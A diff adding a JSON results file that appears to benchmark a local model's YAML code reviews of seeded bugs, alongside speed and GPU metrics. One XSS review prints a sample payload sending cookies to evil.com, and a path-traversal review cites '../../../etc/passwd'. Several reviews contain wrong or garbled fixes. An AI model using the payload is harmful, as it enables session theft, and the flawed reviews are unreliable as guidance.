@@ -1,0 +1,259 @@
+{
+ "label": "llamacpp__laguna-xs-2.1-q4km",
+ "model": "local",
+ "extra": {},
+ "cases": {
+  "async-foreach-transaction": {
+   "seconds": 6.37,
+   "first_token_seconds": 0.62,
+   "prompt_tokens": 1999,
+   "completion_tokens": 921,
+   "prefill_tok_s": 3236.6,
+   "decode_tok_s": 160.1,
+   "finish": "stop",
+   "content": "```yaml\nreview:\n  estimated_effort_to_review_[1-5]: 2\n  relevant_tests: |\n    No\n  key_issues_to_review:\n    - relevant_file: |\n        src/orders/fulfil.ts\n      issue_header: |\n        Async forEach Bug\n      issue_content: |\n        Using forEach with an async callback is a critical bug. The forEach method does not wait for promises to resolve, so the async database queries inside the callback will not complete before the transaction ends. This causes stock_moves records to never be inserted and can lead to data inconsistency. The original for...of loop properly awaited each query sequentially.\n      start_line: 6\n      end_line: 9\n      existing_code: |\n        order.lines.forEach(async (line) => {\n          await tx.query('UPDATE stock SET qty = qty - $1 WHERE sku = $2', [line.qty, line.sku])\n          await tx.query('INSERT INTO stock_moves (sku, qty, order_id) VALUES ($1, $2, $3)', [line.sku, -line.qty, order.id])\n        })\n      improved_code: |\n        for (const line of order.lines) {\n          await tx.query('UPDATE stock SET qty = qty - $1 WHERE sku = $2', [line.qty, line.sku])\n          await tx.query('INSERT INTO stock_moves (sku, qty, order_id) VALUES ($1, $2, $3)', [line.sku, -line.qty, order.id])\n        }\n  security_concerns: |\n    No\n```",
+   "reasoning_chars": 2290
+  },
+  "cache-key-missing-tenant": {
+   "seconds": 4.75,
+   "first_token_seconds": 0.12,
+   "prompt_tokens": 1894,
+   "completion_tokens": 745,
+   "prefill_tok_s": 16464.5,
+   "decode_tok_s": 160.6,
+   "finish": "stop",
+   "content": "```yaml\nreview:\n  estimated_effort_to_review_[1-5]: 2\n  relevant_tests: |\n    No\n  key_issues_to_review:\n    - relevant_file: |\n        src/reports/summary.ts\n      issue_header: |\n        Cache Key Collision\n      issue_content: |\n        The Redis cache key only uses the month parameter but ignores tenantId. This causes different tenants with the same month to share cached results, leading to incorrect data being returned to tenants. For example, Tenant A's summary for January would be returned to Tenant B when they request January summary.\n      start_line: 5\n      end_line: 5\n      existing_code: |\n        const key = `summary:${month}`\n      improved_code: |\n        const key = `summary:${tenantId}:${month}`\n  security_concerns: |\n    Data privacy breach: The cache key collision allows one tenant's sensitive financial data (invoices and amounts) to be exposed to other tenants. This violates data isolation requirements and could lead to unauthorized access to confidential business information across tenant boundaries.\n```",
+   "reasoning_chars": 2136
+  },
+  "clean-extract-function": {
+   "seconds": 20.4,
+   "first_token_seconds": 0.12,
+   "prompt_tokens": 1904,
+   "completion_tokens": 3166,
+   "prefill_tok_s": 15733.8,
+   "decode_tok_s": 156.1,
+   "finish": "stop",
+   "content": "```yaml\nreview:\n  estimated_effort_to_review_[1-5]: 1\n  relevant_tests: |\n    No\n  key_issues_to_review: []\n  security_concerns: |\n    No\n```",
+   "reasoning_chars": 10942
+  },
+  "clean-logging": {
+   "seconds": 6.7,
+   "first_token_seconds": 0.16,
+   "prompt_tokens": 1869,
+   "completion_tokens": 1036,
+   "prefill_tok_s": 11864.7,
+   "decode_tok_s": 158.3,
+   "finish": "stop",
+   "content": "```yaml\nreview:\n  estimated_effort_to_review_[1-5]: 1\n  relevant_tests: |\n    No\n  key_issues_to_review:\n    - relevant_file: |\n        app/importer.py\n      issue_header: |\n        Potential Security Issue\n      issue_content: |\n        The log statement logs the file path which could expose sensitive directory structure or file names in logs. If the path contains sensitive information (e.g., user directories, internal paths), this could leak information to log files or monitoring systems.\n      start_line: 11\n      end_line: 11\n      existing_code: |\n        log.info(\"loaded %d rows from %s\", len(rows), path)\n      improved_code: |\n        log.info(\"loaded %d rows\", len(rows))\n  security_concerns: |\n    Potential information disclosure: The log statement on line 11 logs the full file path which could expose sensitive directory structure or file names in logs. If paths contain user-specific or internal information, this could leak to log files or monitoring systems.\n```",
+   "reasoning_chars": 3743
+  },
+  "clean-parallel-reads": {
+   "seconds": 5.25,
+   "first_token_seconds": 0.12,
+   "prompt_tokens": 1877,
+   "completion_tokens": 814,
+   "prefill_tok_s": 15745.0,
+   "decode_tok_s": 158.8,
+   "finish": "stop",
+   "content": "```yaml\nreview:\n  estimated_effort_to_review_[1-5]: 1\n  relevant_tests: |\n    No\n  key_issues_to_review: |\n    []\n  security_concerns: |\n    No\n```",
+   "reasoning_chars": 3147
+  },
+  "jwt-expiry-units": {
+   "seconds": 5.81,
+   "first_token_seconds": 0.13,
+   "prompt_tokens": 1940,
+   "completion_tokens": 896,
+   "prefill_tok_s": 14945.6,
+   "decode_tok_s": 157.6,
+   "finish": "stop",
+   "content": "```yaml\nreview:\n  estimated_effort_to_review_[1-5]: 2\n  relevant_tests: |\n    No\n  key_issues_to_review:\n    - relevant_file: |\n        src/auth/verify.ts\n      issue_header: |\n        Timestamp Comparison Bug\n      issue_content: |\n        The cache expiration check compares JWT exp (seconds since epoch) with Date.now() (milliseconds since epoch). This causes the cache to never be used because the comparison is always false. For example, exp=1234567890 will never be greater than Date.now()=1234567890000.\n      start_line: 13\n      end_line: 13\n      existing_code: |\n        if (cached && cached.exp > Date.now()) {\n      improved_code: |\n        if (cached && cached.exp * 1000 > Date.now()) {\n  security_concerns: |\n    No\n```",
+   "reasoning_chars": 2687
+  },
+  "large-mixed": {
+   "seconds": 20.86,
+   "first_token_seconds": 0.5,
+   "prompt_tokens": 3629,
+   "completion_tokens": 3066,
+   "prefill_tok_s": 7256.9,
+   "decode_tok_s": 150.6,
+   "finish": "stop",
+   "content": "```yaml\nreview:\n  estimated_effort_to_review_[1-5]: 2\n  relevant_tests: |\n    No\n  key_issues_to_review:\n    - relevant_file: |\n        src/billing/charge.ts\n      issue_header: |\n        Resource Leak\n      issue_content: |\n        The try-finally block was removed, so if gateway.charge() throws an error, the lock won't be released. This causes deadlocks when charging fails.\n      start_line: 5\n      end_line: 13\n      existing_code: |\n        const release = await locks.acquire(accountId)\n        const balance = await balances.get(accountId)\n        if (balance.frozen) {\n          throw new Error('account frozen')\n        }\n        const receipt = await gateway.charge(accountId, cents)\n        release()\n        return receipt\n      improved_code: |\n        const release = await locks.acquire(accountId)\n        try {\n          const balance = await balances.get(accountId)\n          if (balance.frozen) {\n            throw new Error('account frozen')\n          }\n          const receipt = await gateway.charge(accountId, cents)\n          return receipt\n        } finally {\n          release()\n        }\n    - relevant_file: |\n        src/http/client.ts\n      issue_header: |\n        Logic Bug\n      issue_content: |\n        Changed retries default from ?? to ||, which treats 0 as falsy. If retries is explicitly set to 0, it will now default to 3 instead of honoring the 0 value.\n      start_line: 8\n      end_line: 8\n      existing_code: |\n        const retries = options.retries || 3\n      improved_code: |\n        const retries = options.retries ?? 3\n    - relevant_file: |\n        src/jobs/cleanup.ts\n      issue_header: |\n        SQL Injection / Data Loss\n      issue_content: |\n        Operator precedence bug in WHERE clause. Due to AND having higher precedence than OR, the query deletes ALL revoked sessions across all tenants, not just the current tenant's sessions.\n      start_line: 4\n      end_line: 10\n      existing_code: |\n        await db.query(\n          `DELETE FROM sessions\n            WHERE tenant_id = $1\n            AND expires_at < now()\n            OR revoked_at IS NOT NULL`,\n          [tenantId],\n        )\n      improved_code: |\n        await db.query(\n          `DELETE FROM sessions\n            WHERE tenant_id = $1\n            AND (expires_at < now() OR revoked_at IS NOT NULL)`,\n          [tenantId],\n        )\n  security_concerns: |\n    SQL Injection / Data Loss: The cleanup query in src/jobs/cleanup.ts has an operator precedence bug. The WHERE clause is parsed as `(tenant_id = $1 AND expires_at < now()) OR revoked_at IS NOT NULL`, which deletes ALL revoked sessions from ALL tenants, not just the specified tenant's sessions. This is a severe data integrity issue that could cause sessions from other tenants to be incorrectly deleted.\n```",
+   "reasoning_chars": 8907
+  },
+  "late-binding-closure": {
+   "seconds": 5.05,
+   "first_token_seconds": 0.16,
+   "prompt_tokens": 1843,
+   "completion_tokens": 774,
+   "prefill_tok_s": 11547.4,
+   "decode_tok_s": 158.2,
+   "finish": "stop",
+   "content": "```yaml\nreview:\n  estimated_effort_to_review_[1-5]: 2\n  relevant_tests: |\n    No\n  key_issues_to_review:\n    - relevant_file: |\n        app/scheduler.py\n      issue_header: |\n        Lambda Closure Bug\n      issue_content: |\n        The lambda captures `tenant` by reference, not by value. When the scheduled task executes later, all lambdas will reference the final value of `tenant` from the loop, causing all tenants to sync with the last tenant in the list instead of their respective tenants.\n      start_line: 6\n      end_line: 6\n      existing_code: |\n        queue.every_hour(lambda: sync_tenant(tenant))\n      improved_code: |\n        queue.every_hour(lambda t=tenant: sync_tenant(t))\n    - relevant_file: |\n        app/scheduler.py\n      issue_header: |\n        Behavioral Change\n      issue_content: |\n        The scheduling behavior changed from immediate execution (`run_now`) to hourly execution (`every_hour`). This changes when tenant synchronization happens, which may not be the intended behavior for a registration function that should likely sync tenants immediately.\n      start_line: 6\n      end_line: 6\n  security_concerns: |\n    No\n```",
+   "reasoning_chars": 2178
+  },
+  "lock-not-released": {
+   "seconds": 4.6,
+   "first_token_seconds": 0.12,
+   "prompt_tokens": 1941,
+   "completion_tokens": 705,
+   "prefill_tok_s": 15579.8,
+   "decode_tok_s": 157.7,
+   "finish": "stop",
+   "content": "```yaml\nreview:\n  estimated_effort_to_review_[1-5]: 2\n  relevant_tests: |\n    No\n  key_issues_to_review:\n    - relevant_file: |\n        src/billing/charge.ts\n      issue_header: |\n        Resource Leak\n      issue_content: |\n        The try/finally block was removed, causing the lock to never be released if gateway.charge() throws an error. This creates a resource leak where locks remain held indefinitely on failure.\n      start_line: 11\n      end_line: 13\n      existing_code: |\n        const receipt = await gateway.charge(accountId, cents)\n        release()\n        return receipt\n      improved_code: |\n        try {\n          const receipt = await gateway.charge(accountId, cents)\n          return receipt\n        } finally {\n          release()\n        }\n  security_concerns: |\n    No\n```",
+   "reasoning_chars": 2039
+  },
+  "missing-await-authz": {
+   "seconds": 17.26,
+   "first_token_seconds": 0.15,
+   "prompt_tokens": 2108,
+   "completion_tokens": 2649,
+   "prefill_tok_s": 13765.7,
+   "decode_tok_s": 154.9,
+   "finish": "stop",
+   "content": "```yaml\nreview:\n  estimated_effort_to_review_[1-5]: 2\n  relevant_tests: |\n    No\n  key_issues_to_review:\n    - relevant_file: |\n        src/documents/download.ts\n      issue_header: |\n        Missing await on async permission check\n      issue_content: |\n        The canAccess() function is async but is called without await. Since a Promise is always truthy, the condition `if (!canAccess(req.user, doc))` will always evaluate to false, meaning the 403 response is never returned. This completely bypasses the permission system and allows any user to download any document, creating a critical security vulnerability.\n      start_line: 11\n      end_line: 11\n      existing_code: |\n        if (!canAccess(req.user, doc)) {\n      improved_code: |\n        if (!await canAccess(req.user, doc)) {\n  security_concerns: |\n    Missing await on async permission check: The `canAccess()` function returns a Promise<boolean> but is called without `await` in the permission check. Since a Promise object is always truthy in JavaScript, `!canAccess(req.user, doc)` evaluates to `false` regardless of the actual permission result. This means the 403 response is never returned, and any user can download any document, completely bypassing the authorization system.\n```",
+   "reasoning_chars": 9492
+  },
+  "pagination-off-by-one": {
+   "seconds": 3.88,
+   "first_token_seconds": 0.15,
+   "prompt_tokens": 1849,
+   "completion_tokens": 587,
+   "prefill_tok_s": 12182.7,
+   "decode_tok_s": 157.6,
+   "finish": "stop",
+   "content": "```yaml\nreview:\n  estimated_effort_to_review_[1-5]: 1\n  relevant_tests: |\n    No\n  key_issues_to_review:\n    - relevant_file: |\n        src/users/list.ts\n      issue_header: |\n        Pagination Bug\n      issue_content: |\n        The offset calculation is incorrect. With pages numbered from 1, page 1 should start at offset 0, but the current formula `page * limit` gives offset = limit for page 1, causing the first page to skip the first `limit` records. The correct formula should be `(page - 1) * limit`.\n      start_line: 5\n      end_line: 5\n      existing_code: |\n        const offset = page * limit\n      improved_code: |\n        const offset = (page - 1) * limit\n  security_concerns: |\n    No\n```",
+   "reasoning_chars": 1465
+  },
+  "path-traversal": {
+   "seconds": 6.21,
+   "first_token_seconds": 0.14,
+   "prompt_tokens": 1959,
+   "completion_tokens": 955,
+   "prefill_tok_s": 13678.8,
+   "decode_tok_s": 157.3,
+   "finish": "stop",
+   "content": "```yaml\nreview:\n  estimated_effort_to_review_[1-5]: 2\n  relevant_tests: |\n    No\n  key_issues_to_review:\n    - relevant_file: |\n        src/files/read.ts\n      issue_header: |\n        Path Traversal Vulnerability\n      issue_content: |\n        The path traversal check `target.startsWith('/srv')` is insufficient. An attacker can use path traversal sequences like `../` to escape the uploads directory. For example, requesting `../../../etc/passwd` would resolve to `/etc/passwd` which starts with `/srv` is false, but requesting `../secret.txt` from `/srv/uploads` resolves to `/srv/secret.txt` which starts with `/srv` and passes the check, allowing access to files outside the intended directory.\n      start_line: 10\n      end_line: 10\n      existing_code: |\n        if (!target.startsWith('/srv')) {\n      improved_code: |\n        if (!target.startsWith('/srv/uploads')) {\n  security_concerns: |\n    Path traversal vulnerability: The check `target.startsWith('/srv')` allows accessing files in `/srv` directory outside of the intended uploads folder. An attacker could use `../` sequences to access sensitive files like `/srv/config/secrets.txt` or similar. The check should verify the path starts with `/srv/uploads` to ensure files are only served from the uploads directory.\n```",
+   "reasoning_chars": 3163
+  },
+  "rm-empty-variable": {
+   "seconds": 6.39,
+   "first_token_seconds": 0.12,
+   "prompt_tokens": 1799,
+   "completion_tokens": 989,
+   "prefill_tok_s": 14852.1,
+   "decode_tok_s": 157.7,
+   "finish": "stop",
+   "content": "```yaml\nreview:\n  estimated_effort_to_review_[1-5]: 2\n  relevant_tests: |\n    No\n  key_issues_to_review:\n    - relevant_file: |\n        scripts/clean.sh\n      issue_header: |\n        Critical Security Vulnerability\n      issue_content: |\n        The script removes critical safety measures and introduces catastrophic deletion risk. The `set -euo pipefail` was removed, argument validation was replaced with silent acceptance of empty input, and the rm command now deletes all files in the directory without proper quoting or validation. If called without arguments, `rm -rf $BUILD_DIR/*` could expand to `rm -rf /*` and delete the entire filesystem. The original script only deleted the cache subdirectory with proper safeguards.\n      start_line: 3\n      end_line: 5\n      existing_code: |\n        BUILD_DIR=\"$1\"\n        rm -rf $BUILD_DIR/*\n        echo \"cleaned $BUILD_DIR\"\n      improved_code: |\n        BUILD_DIR=\"${1:?usage: clean.sh <build-dir>}\"\n        rm -rf -- \"${BUILD_DIR:?}/cache\"\n        echo \"cleaned $BUILD_DIR\"\n  security_concerns: |\n    Critical security vulnerability: The script can delete the entire filesystem if called without arguments. With an empty BUILD_DIR, `rm -rf $BUILD_DIR/*` expands to `rm -rf /*` which would recursively delete all files starting from root. Additionally, the removal of `set -euo pipefail` disables error checking, and the lack of proper quoting allows word splitting on paths with spaces. The original script safely deleted only the cache subdirectory with proper validation and the `--` separator to prevent option injection.\n```",
+   "reasoning_chars": 2474
+  },
+  "sql-precedence-cross-tenant": {
+   "seconds": 5.1,
+   "first_token_seconds": 0.13,
+   "prompt_tokens": 1853,
+   "completion_tokens": 785,
+   "prefill_tok_s": 14724.0,
+   "decode_tok_s": 157.8,
+   "finish": "stop",
+   "content": "```yaml\nreview:\n  estimated_effort_to_review_[1-5]: 2\n  relevant_tests: |\n    No\n  key_issues_to_review:\n    - relevant_file: |\n        src/jobs/cleanup.ts\n      issue_header: |\n        SQL Operator Precedence Bug\n      issue_content: |\n        The new WHERE clause `tenant_id = $1 AND expires_at < now() OR revoked_at IS NOT NULL` has incorrect operator precedence. Due to SQL's AND/OR precedence rules, this is parsed as `(tenant_id = $1 AND expires_at < now()) OR revoked_at IS NOT NULL`, which will delete ALL revoked sessions across ALL tenants, not just revoked sessions for the specified tenant. This could cause data loss for other tenants.\n      start_line: 5\n      end_line: 8\n      existing_code: |\n        WHERE tenant_id = $1\n          AND expires_at < now()\n          OR revoked_at IS NOT NULL\n      improved_code: |\n        WHERE tenant_id = $1\n          AND (expires_at < now() OR revoked_at IS NOT NULL)\n  security_concerns: |\n    No\n```",
+   "reasoning_chars": 2037
+  },
+  "swallowed-error-reports-success": {
+   "seconds": 4.73,
+   "first_token_seconds": 0.13,
+   "prompt_tokens": 1870,
+   "completion_tokens": 728,
+   "prefill_tok_s": 14938.1,
+   "decode_tok_s": 157.9,
+   "finish": "stop",
+   "content": "```yaml\nreview:\n  estimated_effort_to_review_[1-5]: 2\n  relevant_tests: |\n    No\n  key_issues_to_review:\n    - relevant_file: |\n        app/backup.py\n      issue_header: |\n        Silent Failure\n      issue_content: |\n        The function catches all exceptions and returns True regardless of success. If pg_dump fails (e.g., database doesn't exist, permission denied), the exception is caught, logged at debug level, and the function still returns True, misleading the caller into thinking the backup succeeded.\n      start_line: 11\n      end_line: 13\n      existing_code: |\n    except Exception:\n        log.debug(\"backup failed\")\n      return True\n      improved_code: |\n    except Exception as e:\n        log.error(\"backup failed: %s\", e)\n        return False\n      return True\n  security_concerns: |\n    No\n```",
+   "reasoning_chars": 2379
+  },
+  "vue-v-html-xss": {
+   "seconds": 4.5,
+   "first_token_seconds": 0.13,
+   "prompt_tokens": 1909,
+   "completion_tokens": 690,
+   "prefill_tok_s": 14677.1,
+   "decode_tok_s": 158.0,
+   "finish": "stop",
+   "content": "```yaml\nreview:\n  estimated_effort_to_review_[1-5]: 2\n  relevant_tests: |\n    No\n  key_issues_to_review:\n    - relevant_file: |\n        src/components/Comment.vue\n      issue_header: |\n        XSS Vulnerability\n      issue_content: |\n        The component uses v-html to render user-provided content without sanitization. The formatted computed property only replaces newlines with <br> tags but does not escape or sanitize any HTML/JavaScript in the body prop. An attacker could inject malicious scripts that will execute in users' browsers. For example, if body contains <script>alert('XSS')</script>, it will be rendered and executed.\n      start_line: 11\n      end_line: 11\n      existing_code: |\n        <p v-html=\"formatted\" />\n      improved_code: |\n        <p>{{ formatted }}</p>\n  security_concerns: |\n    XSS vulnerability: The component uses v-html to render user-provided content without any sanitization. The formatted computed property only replaces newlines with <br> tags but allows arbitrary HTML/JavaScript to be injected and executed. An attacker could pass malicious content like <script>document.location='http://evil.com/?cookie='+document.cookie</script> as the body prop, which would execute in victims' browsers when viewing the comment.\n```",
+   "reasoning_chars": 1728
+  },
+  "workflow-pwn-request": {
+   "seconds": 5.47,
+   "first_token_seconds": 0.13,
+   "prompt_tokens": 1915,
+   "completion_tokens": 843,
+   "prefill_tok_s": 14668.5,
+   "decode_tok_s": 157.7,
+   "finish": "stop",
+   "content": "```yaml\nreview:\n  estimated_effort_to_review_[1-5]: 2\n  relevant_tests: |\n    No\n  key_issues_to_review:\n    - relevant_file: |\n        .github/workflows/preview.yml\n      issue_header: |\n        Security Vulnerability\n      issue_content: |\n        Using `pull_request_target` with secrets exposed to the workflow allows malicious PRs from forks to access sensitive credentials. The `DEPLOY_TOKEN` secret is now accessible to any PR author, enabling potential secret exfiltration or unauthorized deployments.\n      start_line: 3\n      end_line: 15\n      existing_code: |\n        on:\n          pull_request:\n        permissions:\n          contents: read\n        jobs:\n          build:\n            runs-on: [self-hosted, linux]\n            steps:\n              - uses: actions/checkout@v5\n              - run: npm ci && npm run build\n      improved_code: |\n        on:\n          pull_request:\n        permissions:\n          contents: read\n        jobs:\n          build:\n            runs-on: [self-hosted, linux]\n            steps:\n              - uses: actions/checkout@v5\n              - run: npm ci && npm run build\n              - env:\n                  DEPLOY_TOKEN: ${{ secrets.DEPLOY_TOKEN }}\n  security_concerns: |\n    Using `pull_request_target` instead of `pull_request` is a critical security vulnerability. This event runs in the context of the base repository, giving it access to secrets like `DEPLOY_TOKEN`. Combined with `contents: write` permissions, this allows any external contributor to submit a PR from a fork that can exfiltrate secrets or perform unauthorized deployments. The `pull_request_target` event should only be used when absolutely necessary and with proper safeguards like restricting to specific branches or using OIDC for authentication instead of long-lived secrets.\n```",
+   "reasoning_chars": 1981
+  },
+  "zero-replaced-by-default": {
+   "seconds": 5.06,
+   "first_token_seconds": 0.14,
+   "prompt_tokens": 1957,
+   "completion_tokens": 774,
+   "prefill_tok_s": 13911.8,
+   "decode_tok_s": 157.2,
+   "finish": "stop",
+   "content": "```yaml\nreview:\n  estimated_effort_to_review_[1-5]: 2\n  relevant_tests: |\n    No\n  key_issues_to_review:\n    - relevant_file: |\n        src/http/client.ts\n      issue_header: |\n        Logic Bug\n      issue_content: |\n        The change from `??` to `||` for retries handling breaks the intended behavior. The comment states \"0 disables retries, required for non-idempotent calls\", but using `||` instead of `??` means that passing `retries: 0` would be treated as falsy and replaced with the default value of 3, completely negating the ability to disable retries.\n      start_line: 8\n      end_line: 8\n      existing_code: |\n        const retries = options.retries || 3\n      improved_code: |\n        const retries = options.retries ?? 3\n  security_concerns: |\n    No\n```",
+   "reasoning_chars": 2163
+  }
+ },
+ "machine_before": {
+  "loadavg": [
+   "3.93",
+   "5.36",
+   "5.99"
+  ],
+  "mem_available_gb": 45.6,
+  "swap_used_gb": 18.8
+ },
+ "first_request_seconds": 0.7,
+ "speed": {
+  "seconds": 8.78,
+  "first_token_seconds": 4.97,
+  "prompt_tokens": 21065,
+  "completion_tokens": 512,
+  "prefill_tok_s": 4235.1,
+  "decode_tok_s": 134.5,
+  "finish": "length",
+  "reasoning_chars": 2040
+ },
+ "gpu_reviews": {
+  "seconds": 138.4,
+  "peak_vram_mib": 22680.0,
+  "avg_power_w": 144.8,
+  "max_power_w": 147.452,
+  "energy_j": 19749,
+  "avg_gpu_util": 97.2,
+  "max_temp_c": 82.0,
+  "power_capped_s": 4.9
+ },
+ "two_parallel": {
+  "wall_seconds": 29.9,
+  "tok_s_total": 149.1
+ },
+ "gpu_run": {
+  "seconds": 180.8,
+  "peak_vram_mib": 22680.0,
+  "avg_power_w": 141.8,
+  "max_power_w": 147.452,
+  "energy_j": 25404,
+  "avg_gpu_util": 95.0,
+  "max_temp_c": 82.0,
+  "power_capped_s": 10.7
+ },
+ "machine_after": {
+  "loadavg": [
+   "4.24",
+   "4.88",
+   "5.69"
+  ],
+  "mem_available_gb": 41.6,
+  "swap_used_gb": 19.5
+ },
+ "median_review_seconds": 5.359999999999999
+}
